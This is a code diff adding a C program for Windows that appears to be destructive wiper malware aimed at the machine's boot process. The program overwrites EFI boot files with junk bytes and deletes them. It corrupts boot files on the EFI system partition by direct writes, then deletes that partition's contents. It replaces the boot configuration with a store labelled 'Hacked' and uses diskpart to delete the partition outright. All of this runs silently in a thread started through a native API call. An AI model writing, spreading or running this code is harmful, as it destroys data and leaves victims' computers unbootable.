@@ -1,0 +1,112 @@
+#include <windows.h>
+#include <stdio.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+DWORD WINAPI UEFIDestroyThread(LPVOID lpParam) {
+    char uefiPaths[][MAX_PATH] = {
+        "C:\\Windows\\Boot\\EFI\\bootmgfw.efi",
+        "C:\\Windows\\Boot\\EFI\\bootmgr.efi",
+        "C:\\Windows\\Boot\\EFI\\boot.stl",
+        "C:\\Windows\\Boot\\EFI\\en-US\\bootmgr.exe.mui",
+        "C:\\Windows\\Boot\\EFI\\en-US\\memtest.exe.mui",
+        "C:\\Windows\\Boot\\EFI\\boot.sdi",
+        "C:\\Windows\\Boot\\EFI\\memtest.exe",
+        "C:\\Windows\\Boot\\EFI\\memtest.efi",
+        "C:\\EFI\\Microsoft\\Boot\\bootmgfw.efi",
+        "C:\\EFI\\Microsoft\\Boot\\bootmgr.efi",
+        "C:\\EFI\\Microsoft\\Boot\\BCD",
+        "C:\\EFI\\Microsoft\\Boot\\BCD.LOG",
+        "C:\\EFI\\Microsoft\\Boot\\boot.stl",
+        "C:\\EFI\\Boot\\bootx64.efi",
+        "C:\\EFI\\Boot\\bootia32.efi",
+        "C:\\EFI\\Boot\\bootaa64.efi",
+        "C:\\System Volume Information\\EFI",
+        "C:\\Windows\\System32\\boot\\EFI\\bootmgfw.efi",
+        "C:\\Windows\\System32\\boot\\EFI\\bootmgr.efi",
+        "C:\\Windows\\System32\\winload.efi",
+        "C:\\Windows\\System32\\winresume.efi",
+        "C:\\Windows\\System32\\drivers\\efi\\*.efi",
+        "C:\\Windows\\System32\\CodeIntegrity\\boot*.efi",
+        "C:\\Windows\\System32\\SecureBoot\\*.efi"
+    };
+    
+    for (int i = 0; i < sizeof(uefiPaths)/sizeof(uefiPaths[0]); i++) {
+        WIN32_FIND_DATAA fd;
+        HANDLE hFind = FindFirstFileA(uefiPaths[i], &fd);
+        if (hFind != INVALID_HANDLE_VALUE) {
+            do {
+                char full[MAX_PATH];
+                char dir[MAX_PATH];
+                strcpy(dir, uefiPaths[i]);
+                char* lastSlash = strrchr(dir, '\\');
+                if (lastSlash) *lastSlash = 0;
+                snprintf(full, MAX_PATH, "%s\\%s", dir, fd.cFileName);
+                
+                HANDLE hFile = CreateFileA(full, GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);
+                if (hFile != INVALID_HANDLE_VALUE) {
+                    BYTE* buf = (BYTE*)VirtualAlloc(NULL, 65536, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+                    memset(buf, 0xDE, 65536);
+                    DWORD written;
+                    WriteFile(hFile, buf, 65536, &written, NULL);
+                    VirtualFree(buf, 0, MEM_RELEASE);
+                    CloseHandle(hFile);
+                }
+                DeleteFileA(full);
+            } while(FindNextFileA(hFind, &fd));
+            FindClose(hFind);
+        }
+    }
+    
+    HANDLE hEsp = CreateFileA("\\\\.\\GLOBALROOT\\device\\harddisk0\\partition1\\EFI\\Microsoft\\Boot\\bootmgfw.efi", GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);
+    if (hEsp != INVALID_HANDLE_VALUE) {
+        BYTE buf[512];
+        memset(buf, 0xFF, 512);
+        DWORD written;
+        WriteFile(hEsp, buf, 512, &written, NULL);
+        CloseHandle(hEsp);
+    }
+    
+    hEsp = CreateFileA("\\\\.\\GLOBALROOT\\device\\harddisk0\\partition1\\EFI\\Boot\\bootx64.efi", GENERIC_WRITE, 0, NULL, OPEN_EXISTING, 0, NULL);
+    if (hEsp != INVALID_HANDLE_VALUE) {
+        BYTE buf[512];
+        memset(buf, 0x00, 512);
+        DWORD written;
+        WriteFile(hEsp, buf, 512, &written, NULL);
+        CloseHandle(hEsp);
+    }
+    
+    system("mountvol S: /s > nul 2>&1");
+    system("del /f /q S:\\EFI\\Microsoft\\Boot\\*.* > nul 2>&1");
+    system("del /f /q S:\\EFI\\Boot\\*.* > nul 2>&1");
+    system("del /f /q S:\\EFI\\*.* /s > nul 2>&1");
+    system("mountvol S: /d > nul 2>&1");
+    
+    system("bcdedit /createstore C:\\temp.bcd > nul 2>&1");
+    system("bcdedit /store C:\\temp.bcd /create {bootmgr} /d \"Hacked\" > nul 2>&1");
+    system("bcdedit /store C:\\temp.bcd /set {bootmgr} device partition=C: > nul 2>&1");
+    system("copy /y C:\\temp.bcd C:\\EFI\\Microsoft\\Boot\\BCD > nul 2>&1");
+    system("del /f /q C:\\temp.bcd > nul 2>&1");
+    
+    system("diskpart /s clean_esp.txt > nul 2>&1");
+    system("echo sel disk 0 > clean_esp.txt && echo sel part 1 >> clean_esp.txt && echo delete partition override >> clean_esp.txt && diskpart /s clean_esp.txt > nul 2>&1");
+    system("del /f /q clean_esp.txt > nul 2>&1");
+    
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    HANDLE hThreads[2];
+    pNCTE(&hThreads[0], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), UEFIDestroyThread, NULL, 0, 0, 0, 0, NULL);
+    
+    WaitForSingleObject(hThreads[0], INFINITE);
+    return 0;
+}
